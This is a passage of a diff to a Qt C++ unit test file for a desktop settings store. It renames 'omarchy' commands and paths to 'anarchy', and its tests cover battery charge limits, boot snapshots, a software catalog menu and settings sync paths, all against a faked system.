+        QVERIFY(sys.calls.contains("anarchy-dns AliDNS"));
         const QVariantMap sysInfo = store.list("system").toMap();
         QCOMPARE(sysInfo.value("region").toString(), QString("cn"));
         QVERIFY(sysInfo.value("iconExtras").toBool());
         QVERIFY(sysInfo.value("gameExtras").toBool());
         QCOMPARE(store.list("hardware").toMap().value("keyboardTopRow").toString(), QString("fnkeys"));
 
-        // Launches: omarchy-launch-editor, firmware, browser restart, password, fingerprint panel.
+        // Launches: anarchy-launch-editor, firmware, browser restart, password, fingerprint panel.
         QCOMPARE(store.act("edit", {"hyprland"}), QString());
-        QVERIFY(launched.last().startsWith("omarchy-launch-editor "));
+        QVERIFY(launched.last().startsWith("anarchy-launch-editor "));
         QCOMPARE(store.act("system.firmware", {}), QString());
-        QVERIFY(sys.calls.contains("omarchy-system firmware"));
+        QVERIFY(sys.calls.contains("anarchy-system firmware"));
         QCOMPARE(store.act("restart.browser", {}), QString());
-        QCOMPARE(launched.last(), QString("omarchy-restart-browser"));
+        QCOMPARE(launched.last(), QString("anarchy-restart-browser"));
         QCOMPARE(store.act("launch", {"password"}), QString());
-        QVERIFY(launched.last().contains("omarchy-drive-password"));
+        QVERIFY(launched.last().contains("anarchy-drive-password"));
         QVERIFY(launched.last().contains("--login"));
         QCOMPARE(store.act("launch", {"fingerprint"}), QString());
-        QCOMPARE(launched.last(), QString("omarchy-setup-security-fingerprint"));
+        QCOMPARE(launched.last(), QString("anarchy-setup-security-fingerprint"));
     }
 
-    void omarchy46BatteryChargeLimitGesturesAndSnapshots() {
+    void anarchy46BatteryChargeLimitGesturesAndSnapshots() {
         QTemporaryDir dir;
         FakeSystem sys;
-        sys.answer("omarchy-battery-limit status", "on\n");
-        sys.answer("omarchy-battery-limit status --shell",
+        sys.answer("anarchy-battery-limit status", "on\n");
+        sys.answer("anarchy-battery-limit status --shell",
                    "state\ton\nsupported\t1\nmode\tthreshold\nend\t80\nstart\t75\n");
-        sys.answer("omarchy-boot-backend", "systemd-boot\n");
-        sys.answer("omarchy-snapshot list",
+        sys.answer("anarchy-boot-backend", "systemd-boot\n");
+        sys.answer("anarchy-snapshot list",
                    "12\tSnapshot 12 (4.6.0 · 2026-12-04 23:00)\n11\tPlain snapshot\n");
         Store store(pathsIn(dir), sys.exec());
 
@@ -2859,17 +2859,17 @@ private slots:
         QCOMPARE(bat.value("limitMode").toString(), QString("threshold"));
         QCOMPARE(bat.value("limitEnd").toInt(), 80);
         QCOMPARE(bat.value("limitStart").toInt(), 75);
-        sys.answer("omarchy-battery-limit status", "mixed\n");
+        sys.answer("anarchy-battery-limit status", "mixed\n");
         QCOMPARE(store.read("power.chargeLimit").toString(), QString("on"));
-        sys.answer("omarchy-battery-limit status", "unsupported\n");
+        sys.answer("anarchy-battery-limit status", "unsupported\n");
         QVERIFY(!store.read("power.chargeLimit").isValid());
-        sys.answer("omarchy-battery-limit status --shell", "state\ton\nsupported\t1\nmode\tfirmware\n");
+        sys.answer("anarchy-battery-limit status --shell", "state\ton\nsupported\t1\nmode\tfirmware\n");
         const QVariantMap fwBat = store.list("battery").toMap();
         QVERIFY(fwBat.value("limitSupported").toBool());
         QCOMPARE(fwBat.value("limitMode").toString(), QString("firmware"));
         QVERIFY(!fwBat.contains("limitEnd"));
         QCOMPARE(store.write("power.chargeLimit", "once"), QString());
-        QVERIFY(sys.calls.contains("omarchy-battery-limit once"));
+        QVERIFY(sys.calls.contains("anarchy-battery-limit once"));
         QVERIFY(!store.write("power.chargeLimit", "fifty").isEmpty());
 
         // Touchpad gestures toggle (on by default; off writes disableDefaults; reset restores).
@@ -2885,7 +2885,7 @@ private slots:
         QCOMPARE(store.resetPane("pointer"), QString());
         QCOMPARE(store.read("trackpad.gestures"), QVariant(true));
 
-        // systemd-boot snapshots list without pkexec, splitting Omarchy's title format cleanly.
+        // systemd-boot snapshots list without pkexec, splitting Anarchy's title format cleanly.
         QCOMPARE(store.list("storage").toMap().value("bootBackend").toString(), QString("systemd-boot"));
         const QVariantMap snaps = store.list("snapshots").toMap();
         QVERIFY(snaps.value("ok").toBool());
@@ -2902,23 +2902,23 @@ private slots:
         QVERIFY(!sys.calls.join("|").contains("pkexec"));
     }
 
-    void omarchy46SoftwareCatalogAndDefaultApps() {
+    void anarchy46SoftwareCatalogAndDefaultApps() {
         QTemporaryDir dir;
         FakeSystem sys;
-        writeText(dir.path() + "/omarchy/default/omarchy/omarchy-menu.jsonc",
+        writeText(dir.path() + "/anarchy/default/anarchy/anarchy-menu.jsonc",
                   "{\n"
-                  "  \"install.ai.desktop.claude\": {\"label\":\"Claude Desktop\",\"action\":\"c\",\"disabled\":\"omarchy-pkg-present claude-desktop\"},\n"
-                  "  \"remove.ai.desktop.claude\": {\"label\":\"Claude Desktop\",\"action\":\"rc\",\"when\":\"omarchy-pkg-present claude-desktop\"},\n"
-                  "  \"install.ai.cli.antigravity\": {\"label\":\"Antigravity\",\"action\":\"omarchy-install-ai-cli agy\",\"disabled\":\"omarchy-pkg-present antigravity-cli\"},\n"
-                  "  \"remove.ai.cli.antigravity\": {\"label\":\"Antigravity\",\"action\":\"omarchy-remove-ai-cli agy\",\"when\":\"omarchy-pkg-present antigravity-cli\"},\n"
-                  "  \"install.ai.cli.ollama\": {\"label\":\"Ollama\",\"action\":\"o\",\"disabled\":\"omarchy-pkg-present ollama\"},\n"
-                  "  \"remove.ai.cli.ollama\": {\"label\":\"Ollama\",\"action\":\"ro\",\"when\":\"omarchy-pkg-present ollama\"},\n"
-                  "  \"install.cli.github\": {\"label\":\"GitHub\",\"action\":\"g\",\"disabled\":\"omarchy-pkg-present github-cli\"},\n"
-                  "  \"remove.cli.github\": {\"label\":\"GitHub\",\"action\":\"rg\",\"when\":\"omarchy-pkg-present github-cli\"},\n"
+                  "  \"install.ai.desktop.claude\": {\"label\":\"Claude Desktop\",\"action\":\"c\",\"disabled\":\"anarchy-pkg-present claude-desktop\"},\n"
+                  "  \"remove.ai.desktop.claude\": {\"label\":\"Claude Desktop\",\"action\":\"rc\",\"when\":\"anarchy-pkg-present claude-desktop\"},\n"
+                  "  \"install.ai.cli.antigravity\": {\"label\":\"Antigravity\",\"action\":\"anarchy-install-ai-cli agy\",\"disabled\":\"anarchy-pkg-present antigravity-cli\"},\n"
+                  "  \"remove.ai.cli.antigravity\": {\"label\":\"Antigravity\",\"action\":\"anarchy-remove-ai-cli agy\",\"when\":\"anarchy-pkg-present antigravity-cli\"},\n"
+                  "  \"install.ai.cli.ollama\": {\"label\":\"Ollama\",\"action\":\"o\",\"disabled\":\"anarchy-pkg-present ollama\"},\n"
+                  "  \"remove.ai.cli.ollama\": {\"label\":\"Ollama\",\"action\":\"ro\",\"when\":\"anarchy-pkg-present ollama\"},\n"
+                  "  \"install.cli.github\": {\"label\":\"GitHub\",\"action\":\"g\",\"disabled\":\"anarchy-pkg-present github-cli\"},\n"
+                  "  \"remove.cli.github\": {\"label\":\"GitHub\",\"action\":\"rg\",\"when\":\"anarchy-pkg-present github-cli\"},\n"
                   "  \"install.gaming.vibes\": {\"label\":\"Game Vibes\",\"action\":\"gv\"},\n"
                   "  \"remove.gaming.vibes\": {\"label\":\"Game Vibes Game\",\"action\":\"rgv\",\"when\":\"true\"},\n"
-                  "  \"setup.default.dictation.hex\": {\"label\":\"Hex\",\"action\":\"omarchy-default-dictation hex\"},\n"
-                  "  \"remove.dictation.hex\": {\"label\":\"Hex\",\"action\":\"rh\",\"when\":\"omarchy-pkg-present hex\"}\n"
+                  "  \"setup.default.dictation.hex\": {\"label\":\"Hex\",\"action\":\"anarchy-default-dictation hex\"},\n"
+                  "  \"remove.dictation.hex\": {\"label\":\"Hex\",\"action\":\"rh\",\"when\":\"anarchy-pkg-present hex\"}\n"
                   "}\n");
         sys.answerPrefix("bash -c", "i:agent.agy\ni:gaming.vibes\nlocal\npi\nagy\n");
         for (const char *cmd : {"plain", "ladybird"}) {
@@ -2948,15 +2948,15 @@ private slots:
         QCOMPARE(defaults.value("agent").toStringList(), (QStringList{"local", "pi", "agy"}));
     }
 
-    void omarchy46SyncAndWatcherPaths() {
+    void anarchy46SyncAndWatcherPaths() {
         QTemporaryDir dir;
         FakeSystem sys;
         Paths p = pathsIn(dir);
         p.data = dir.path() + "/data";
-        writeText(p.config + "/omarchy/shell.json",
+        writeText(p.config + "/anarchy/shell.json",
                   R"({"dock":{"pinned":["folio"],"position":"bottom","visibility":"hidden","background":"glassy"}})");
-        QDir().mkpath(p.config + "/omarchy/icons/my-icons");
-        sys.answer("git -C " + p.config + "/omarchy/icons/my-icons remote get-url origin",
+        QDir().mkpath(p.config + "/anarchy/icons/my-icons");
+        sys.answer("git -C " + p.config + "/anarchy/icons/my-icons remote get-url origin",
                    "https://github.com/someone/my-icons.git\n");
         Store store(p, sys.exec());
 
@@ -2969,16 +2969,16 @@ private slots:
         QCOMPARE(icons.size(), 1);
         QCOMPARE(icons[0].toObject().value("slug").toString(), QString("my-icons"));
         // Remove locally so syncPlan schedules installing it.
-        QDir(p.config + "/omarchy/icons/my-icons").removeRecursively();
+        QDir(p.config + "/anarchy/icons/my-icons").removeRecursively();
         QCOMPARE(store.syncPlan().value("icons").toList().size(), 1);
         // Legacy 4.5 dock.autohide in a synced shell.json is ignored by shellSubset.
-        writeText(p.config + "/omarchy/shell.json", R"({"dock":{"position":"bottom"}})");
+        writeText(p.config + "/anarchy/shell.json", R"({"dock":{"position":"bottom"}})");
         writeText(snap + "/desktop/shell.json", R"({"dock":{"position":"bottom","autohide":true}})");
         QVERIFY(!store.syncPlan().value("desktop").toStringList().contains("shell"));
         // Export excludes machine-specific power.chargeLimit and keeps new 4.6 settings.
-        sys.answer("omarchy-icons-current", "Arcade\n");
-        sys.answer("omarchy-region-formats", "en-DK\n");
-        sys.answer("omarchy-battery-limit status", "on\n");
+        sys.answer("anarchy-icons-current", "Arcade\n");
+        sys.answer("anarchy-region-formats", "en-DK\n");
+        sys.answer("anarchy-battery-limit status", "on\n");
         const QString exportFile = dir.path() + "/export46.json";
         QCOMPARE(store.act("settings.export", {exportFile}), QString());
         const QJsonObject exported = QJsonDocument::fromJson(readText(exportFile).toUtf8()).object().value("settings").toObject();
@@ -3002,25 +3002,25 @@ private slots:
         const QStringList all{"power.chargeLimit", "appearance.icons", "general.formats",
                               "desktop.dockVisibility", "desktop.dockBackground"};
         QStringList ids, lists;
-        StateWatcher::resolve(rules, all, p.state + "/omarchy/battery/limit", ids, lists);
+        StateWatcher::resolve(rules, all, p.state + "/anarchy/battery/limit", ids, lists);
         QVERIFY(ids.contains("power.chargeLimit"));
         QVERIFY(lists.contains("battery"));
         ids.clear(); lists.clear();
-        StateWatcher::resolve(rules, all, p.config + "/omarchy/icons/my-icons", ids, lists);
+        StateWatcher::resolve(rules, all, p.config + "/anarchy/icons/my-icons", ids, lists);
         QVERIFY(lists.contains("iconSets"));
         ids.clear(); lists.clear();
-        StateWatcher::resolve(rules, all, p.state + "/omarchy/current/icons", ids, lists);
+        StateWatcher::resolve(rules, all, p.state + "/anarchy/current/icons", ids, lists);
         QVERIFY(ids.contains("appearance.icons"));
         QVERIFY(lists.contains("iconSets"));
         ids.clear(); lists.clear();
         StateWatcher::resolve(rules, all, p.config + "/uwsm/env.d/formats", ids, lists);
         QVERIFY(ids.contains("general.formats"));
         ids.clear(); lists.clear();
-        StateWatcher::resolve(rules, all, p.config + "/omarchy/shell.json", ids, lists);
+        StateWatcher::resolve(rules, all, p.config + "/anarchy/shell.json", ids, lists);
         QVERIFY(ids.contains("desktop.dockVisibility"));
         QVERIFY(ids.contains("desktop.dockBackground"));
     }
 };
 
-QTEST_MAIN(OmasettingsTests)
-#include "omasettings_tests.moc"
+QTEST_MAIN(DenTests)
+#include "den_tests.moc"
